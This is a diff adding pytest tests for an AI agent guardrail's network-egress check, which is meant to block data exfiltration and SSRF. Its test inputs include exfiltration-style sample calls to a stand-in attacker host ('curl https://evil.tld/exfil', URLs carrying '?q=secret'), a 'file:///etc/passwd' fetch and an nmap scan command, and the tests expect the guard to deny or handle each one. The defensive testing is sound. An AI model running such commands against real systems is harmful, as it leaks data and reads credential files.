@@ -136,3 +136,125 @@ def test_session_guard_enforces_budget_from_live_metrics(tmp_path):
     assert exhausted and "cost" in why
     # The stop is audited (once) to the ledger for accountability.
     assert any(e["type"] == "resource_budget_stop" for e in ledger.read())
+
+
+# --------------------------------------------------------------------------- #
+# LLM02 network egress (IMP-009): data exfiltration & SSRF
+# --------------------------------------------------------------------------- #
+
+
+def _egress_profile(mode, allow_domains=None):
+    from harness.guardrails.profiles import ExecutionRules, GuardrailProfile, NetworkEgress
+
+    return GuardrailProfile(
+        name="egress-test",
+        execution=ExecutionRules(
+            network_egress=NetworkEgress(mode=mode, allow_domains=allow_domains or [])
+        ),
+    )
+
+
+def test_egress_abstains_on_non_networked_action():
+    from harness.guardrails.checks import network_check
+
+    prof = _egress_profile("deny")
+    # tool call with no destination in its args -> abstain (None), never blocked
+    assert (
+        network_check.check(Action.tool_call("read", {"path": "a.txt"}), prof, EvalContext())
+        is None
+    )
+    # a kind the check does not own -> abstain
+    assert network_check.check(Action(kind="memory_write", text="x"), prof, EvalContext()) is None
+
+
+def test_egress_deny_mode_blocks_all_outbound():
+    from harness.guardrails.checks import network_check
+
+    prof = _egress_profile("deny")
+    d = network_check.check(
+        Action.tool_call("http_get", {"url": "https://example.com/p"}), prof, EvalContext()
+    )
+    assert d.effect == "deny" and d.control == "LLM02"
+
+
+def test_egress_allowlist_permits_domain_and_subdomains_only():
+    from harness.guardrails.checks import network_check
+
+    prof = _egress_profile("allowlist", ["example.com"])
+    ok = network_check.check(
+        Action.tool_call("http_get", {"url": "https://api.example.com/x"}), prof, EvalContext()
+    )
+    assert ok.effect == "allow"
+    bad = network_check.check(
+        Action.tool_call("http_get", {"url": "https://evil.tld/?q=secret"}), prof, EvalContext()
+    )
+    assert bad.effect == "deny" and "evil.tld" in bad.reason
+
+
+def test_egress_scope_only_uses_authorized_scope():
+    from harness.guardrails.checks import network_check
+
+    prof = _egress_profile("scope-only")
+    ctx = EvalContext(authorized_scopes=["example.com"])
+    ok = network_check.check(
+        Action.tool_call("http_get", {"url": "https://www.example.com"}), prof, ctx
+    )
+    assert ok.effect == "allow"
+    # host outside the authorized scope -> deny
+    assert (
+        network_check.check(
+            Action.tool_call("http_get", {"url": "https://other.tld"}), prof, ctx
+        ).effect
+        == "deny"
+    )
+    # empty scope -> nothing is in scope -> deny (default-deny)
+    assert (
+        network_check.check(
+            Action.tool_call("http_get", {"url": "https://example.com"}), prof, EvalContext()
+        ).effect
+        == "deny"
+    )
+
+
+def test_egress_fail_closed_on_unparseable_destination():
+    from harness.guardrails.checks import network_check
+
+    prof = _egress_profile("allowlist", ["example.com"])
+    # a declared destination that yields no host (e.g. a hostless URL) -> fail closed
+    d = network_check.check(
+        Action.tool_call("fetch", {"endpoint": "file:///etc/passwd"}), prof, EvalContext()
+    )
+    assert d.effect == "deny" and "fail-closed" in d.reason
+
+
+def test_egress_gates_sandbox_command_urls():
+    from harness.guardrails.checks import network_check
+
+    prof = _egress_profile("deny")
+    d = network_check.check(
+        Action.sandbox_command("curl https://evil.tld/exfil"), prof, EvalContext()
+    )
+    assert d.effect == "deny" and d.control == "LLM02"
+    # a shell command with no URL -> abstain (bare hosts are left to the sandbox egress proxy)
+    assert (
+        network_check.check(Action.sandbox_command("nmap -p80 internalhost"), prof, EvalContext())
+        is None
+    )
+
+
+def test_session_guard_enforces_egress_end_to_end():
+    # read-only profile: http_get is allowed, egress is scope-only. The full path
+    # gate -> engine -> network_check must deny an out-of-scope exfil destination.
+    prof = _profiles()["read-only"]
+    eng = GuardrailEngine()
+
+    no_scope = SessionGuard(eng, prof, ["http_get"], authorized_scopes=[])
+    allowed, reason = no_scope.gate("http_get", {"url": "https://evil.tld/?q=secret"})
+    assert not allowed and "egress" in reason
+
+    in_scope = SessionGuard(eng, prof, ["http_get"], authorized_scopes=["example.com"])
+    ok, _ = in_scope.gate("http_get", {"url": "https://example.com/path"})
+    assert ok
+    # a different host is still denied even with a scope authorized
+    denied, _ = in_scope.gate("http_get", {"url": "https://evil.tld"})
+    assert not denied
